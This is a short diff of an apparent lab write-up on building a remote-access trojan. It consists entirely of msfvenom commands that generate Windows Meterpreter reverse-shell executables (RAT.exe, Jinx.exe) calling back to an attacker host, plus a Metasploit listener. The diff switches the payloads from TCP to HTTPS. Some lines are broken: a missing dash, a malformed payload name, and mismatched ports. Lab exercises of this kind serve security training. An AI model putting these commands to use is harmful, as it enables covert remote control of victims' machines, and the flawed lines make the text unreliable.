@@ -22,12 +22,12 @@ Premise: **Create and explain the options used to create a RAT and set up a list
 **Commands Used:**
 ```bash
 # Payload Generation
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.67 LPORT=12345 f exe > RAT.exe
+msfvenom -p windows/x64/meterpreter/https LHOST=10.0.17.67 LPORT=12345 f exe > RAT.exe
 
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.67 LPORT=12346 -f exe > Jinx.exe
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.67 LPORT=12346 -f exe > Jinx.exe
 # Listener Setup
 use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp
+set payload windows/x64/meterpreter/reverse_https
 set LHOST 10.0.17.67
 set LPORT 12345
 run
